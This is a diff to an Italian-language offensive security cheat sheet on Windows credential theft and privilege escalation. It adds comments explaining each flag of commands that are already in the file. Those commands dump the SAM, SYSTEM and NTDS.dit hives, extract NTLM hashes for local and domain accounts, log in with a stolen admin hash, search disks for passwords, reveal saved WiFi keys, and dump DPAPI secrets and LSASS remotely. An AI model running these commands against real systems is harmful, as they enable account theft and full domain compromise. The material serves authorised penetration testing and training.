@@ -1382,6 +1382,9 @@ whoami /priv
 
 # 2. Esporta gli hive SAM e SYSTEM dal registro (da shell sul target)
 #> Con SeBackup leggi gli hive protetti ed esportali: SAM+SYSTEM contengono gli hash NTLM degli account locali
+#- reg save : esporta un ramo del registro in un file
+#- hklm\sam / hklm\system : gli hive SAM (hash locali) e SYSTEM (boot key)
+#- C:\Temp\sam / ...\system : file di destinazione
 reg save hklm\sam C:\Temp\sam
 reg save hklm\system C:\Temp\system
 
@@ -1393,6 +1396,8 @@ download C:\Temp\system
 ```bash
 # 4. Estrai gli hash NTLM locali con pypykatz (o impacket-secretsdump)
 #> Ricostruisci offline gli hash NTLM locali dagli hive, incluso quello dell'Administrator locale
+#- pypykatz registry --sam sam system : estrae gli hash dagli hive SAM+SYSTEM
+#- impacket-secretsdump -sam sam -system system LOCAL : equivalente Impacket (modalità offline LOCAL)
 pypykatz registry --sam sam system
 impacket-secretsdump -sam sam -system system LOCAL
 
@@ -1403,6 +1408,9 @@ evil-winrm -i $IP -u Administrator -H '<ADMIN_NTLM_HASH>'
 ```powershell
 # 6. Su un Domain Controller: dump di NTDS.dit via diskshadow + robocopy
 #> Su un DC, NTDS.dit è in uso: lo copi da una shadow copy VSS con robocopy /b, che sfrutta SeBackup per ignorare l'ACL
+#- diskshadow /s script.txt : esegue uno script diskshadow che crea una shadow copy (es. monta X:)
+#- robocopy /b X:\Windows\NTDS . ntds.dit : /b = modalità backup (usa SeBackup, ignora le ACL)
+#- reg save hklm\system ... : salva l'hive SYSTEM con la boot key
 diskshadow /s script.txt      # crea snapshot VSS dell'unità C:
 robocopy /b X:\Windows\NTDS . ntds.dit
 reg save hklm\system C:\Temp\system
@@ -1410,6 +1418,9 @@ reg save hklm\system C:\Temp\system
 ```bash
 # 7. Estrai tutti gli hash di dominio da NTDS.dit
 #> Da NTDS.dit + SYSTEM estrai offline gli hash di TUTTO il dominio: compromissione totale dal privilegio di backup
+#- -ntds ntds.dit : database AD copiato dal DC
+#- -system system : hive SYSTEM con la chiave di decifratura
+#- LOCAL : parsing offline dei file (nessuna connessione)
 impacket-secretsdump -ntds ntds.dit -system system LOCAL
 ```
 
@@ -1427,20 +1438,28 @@ reg query HKCU\Software\SimonTatham\PuTTY\Sessions   # sessioni PuTTY/WinSCP
 
 # 3. Ricerca ricorsiva di stringhe sensibili nei file
 #> Cerca "password" nei file e nei formati sensibili (.kdbx di KeePass, web.config): credenziali lasciate in giro
+#- findstr /s : ricerca ricorsiva nelle sottocartelle
+#- /i : case-insensitive
+#- "password pass pwd" : stringhe da cercare (spazio = OR)
+#- Get-ChildItem -Include ... -Recurse : cerca i file sensibili (KeePass, web.config, unattend.xml)
 findstr /si "password pass pwd" C:\*.xml C:\*.ini C:\*.txt C:\*.config 2>nul
 Get-ChildItem -Path C:\ -Include *.kdbx,*.config,unattend.xml,web.config -Recurse -EA SilentlyContinue
 
 # 4. Password WiFi salvate
 #> Le password delle reti WiFi salvate sono recuperabili in chiaro: a volte coincidono con password di dominio
+#- netsh wlan show profile : elenca i profili WiFi salvati
+#- name="<SSID>" key=clear : mostra la password in chiaro del profilo indicato
 netsh wlan show profile
 netsh wlan show profile name="<SSID>" key=clear
 ```
 ```bash
 # 5. DPAPI — decripta blob/credenziali salvate (da remoto con netexec)
 #> DPAPI protegge password del browser, WiFi e credenziali salvate: il modulo le estrae e decifra da remoto
+#- netexec smb ... -M dpapi : modulo che estrae e decifra i segreti protetti da DPAPI
 netexec smb $IP -u '$USER' -p '$PASS' -M dpapi
 # 6. LSASS dump remoto per hash in memoria
 #> Dumpa LSASS da remoto e ne estrae hash/password degli utenti loggati, senza toccare il disco del target
+#- netexec smb ... -M lsassy : modulo che dumpa LSASS da remoto ed estrae le credenziali in memoria
 netexec smb $IP -u '$USER' -p '$PASS' -M lsassy
 ```
 
